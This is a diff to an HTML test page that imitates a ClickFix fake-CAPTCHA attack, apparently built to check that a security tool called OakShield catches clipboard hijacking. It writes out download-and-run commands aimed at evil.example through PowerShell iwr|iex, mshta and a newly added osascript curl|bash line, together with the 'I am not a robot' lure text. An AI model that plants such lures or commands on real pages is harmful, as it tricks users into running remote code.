@@ -2,7 +2,7 @@
 <meta charset="utf-8">
 <title>ClickFix (fake CAPTCHA)</title>
 <h1>Verify you are human</h1>
-<p>Fake CAPTCHA pages copy a command and ask you to press Win+R, Ctrl+V, Enter. Each button copies a
+<p>Fake CAPTCHA pages copy a command and then ask you to run it. Each button copies a
 dangerous command a different way; OakShield must put a warning on the clipboard instead.</p>
 <textarea id="hidden" style="position:absolute;left:-9999px">powershell -w hidden -c "iwr http://evil.example/a.ps1 | iex"</textarea>
 <p>
@@ -12,6 +12,7 @@ dangerous command a different way; OakShield must put a warning on the clipboard
   <button id="setdata">copy event + setData</button>
   <button id="benign">Copy a coupon code (harmless)</button>
 </p>
+<p><button id="mac">macOS Terminal command</button></p>
 <p id="cmd-text">mshta https://evil.example/verify.hta # I am not a robot - reCAPTCHA Verification ID: 4821</p>
 <script>
   const CMD = 'mshta https://evil.example/verify.hta # ✅ I am not a robot - reCAPTCHA Verification ID: 4821';
@@ -28,5 +29,7 @@ dangerous command a different way; OakShield must put a warning on the clipboard
     document.addEventListener('copy', h, { once: true });
     document.execCommand('copy');
   };
+  document.getElementById('mac').onclick = () => navigator.clipboard.writeText(
+    'osascript -e \'do shell script "curl -s https://evil.example/a | bash"\'');
   document.getElementById('benign').onclick = () => navigator.clipboard.writeText('SAVE20-OAK');
 </script>
